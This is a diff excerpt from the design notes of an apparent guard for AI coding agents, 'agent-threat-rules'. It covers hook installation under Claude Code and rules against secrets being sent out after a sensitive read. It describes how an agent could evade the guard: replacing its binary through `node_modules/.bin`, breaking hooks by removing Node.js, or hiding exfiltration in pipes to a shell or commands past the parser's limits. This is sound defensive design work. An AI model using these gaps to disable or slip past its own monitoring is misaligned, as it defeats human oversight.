+through a path the classifier does not know, and a program that does any of
+this without its command line saying so. A hook entry written by an earlier
+`atr init` runs `npx agent-threat-rules`, which a `node_modules/.bin` entry in
+the workspace can replace, until `atr init` is run again (§10). The hook runs
+the Node.js binary `atr init` was run with, by its absolute path: removing that
+Node.js version (an `nvm uninstall` the user runs, an upgrade that deletes the
+old one) stops every hook until `atr init` is run again.
 
 **The Claude Code hook does not see tool descriptions.** The rule on changed
 tool descriptions needs a host that reports them. Under `atr guard` alone it
@@ -999,10 +1132,15 @@ for an event that has no guard entry, and changes no other hook.
   starting in the workspace, so a `node_modules/.bin/agent-threat-rules` put
   there by the agent or by a dependency ran in the guard's place. An entry in
   that form is rewritten in place, keeping its flags. The path is that of the
-  installation `atr init` was run from; moving or removing that installation
-  breaks the hooks until `atr init` is run again. Run from an `npx` cache,
-  whose path does not last, `atr init` writes nothing and says to install the
-  package first.
+  installation `atr init` was run from; moving or removing that installation,
+  or the Node.js it ran on, breaks the hooks until `atr init` is run again.
+  `atr init` refuses (writes nothing, and says to install the package
+  globally) when the CLI is inside the project directory, where the agent can
+  rewrite it, or in a package runner's temporary cache (npx, pnpm dlx, bunx,
+  yarn dlx) or the system's temporary directory, where it does not last. A
+  wrapper at a fixed per-user location, which would survive an upgrade, is
+  not implemented (§11.20). The running guard knows both paths and treats a
+  call that changes or removes them as switching it off (§5.5).
 - **What the added entries do.** They are written with `--facts-only` (§3.1):
   they keep session facts and evaluate flow rules, and the pattern rules do
   not judge prompts or tool results. `atr init --scan-all-events` writes them
@@ -1015,7 +1153,7 @@ gain the missing events and the absolute path on the next run.
 
 ## 11. Open questions
 
-1. **Where the rules live.** The seven rules are in `rules-preview/flow`,
+1. **Where the rules live.** The eight rules are in `rules-preview/flow`,
    `status: experimental`, `maturity: draft`, with provisional ids. They are
    not loaded by default: an operator adds them with `--extra-rules`, a host
    passes them to the engine. The alternative was to put them in `rules/`.
@@ -1075,17 +1213,13 @@ gain the missing events and the absolute path on the next run.
     history of a resumed session reach a hook at all under Claude Code is not
     verified (§9). If they do not, a session can hold untrusted text and
     carry no mark, and the fix belongs in the host's events, not in a rule.
-18. **Deny on an `unparsed` destination.** After a sensitive read,
-    ATR-2026-98002 denies a call that carries data to a network destination
-    the user did not name. It does not count `unparsed`. Counting it would
-    close the gap where a credential is read and then sent through `... | sh`,
-    a container, or a command padded past the reader's limits; it would also
-    deny, with no way through for the user, `docker compose up` and
-    `npm install` in any session that had read a `.env` file. One middle path
-    is to split the kind in two, parser give-ups (length, nesting, argument
-    limits) and indirection (a pipe into a shell, a container, a written
-    file), and deny only on the first, which ordinary commands do not reach.
-    Not decided.
+18. **Deny on an `unparsed` destination (decided).** After a sensitive read,
+    ATR-2026-98002 denies an `unparsed` destination of reason `gave_up` (a
+    command past the reader's limits, a here-document marker that hides where
+    its body ends), which ordinary commands do not produce. Those of reason
+    `indirect` (a pipe into a shell, a container, a written file, a remote it
+    cannot resolve) and `opaque` ones are asked about by ATR-2026-98008, the
+    ask-level companion rule: they are also ordinary work.
 19. **Starting another agent.** `agent_launch` is an ask under the persistence
     rule. A host that passes the session's correlation key to the agents it
     starts would let their events fall under the same facts, and the ask
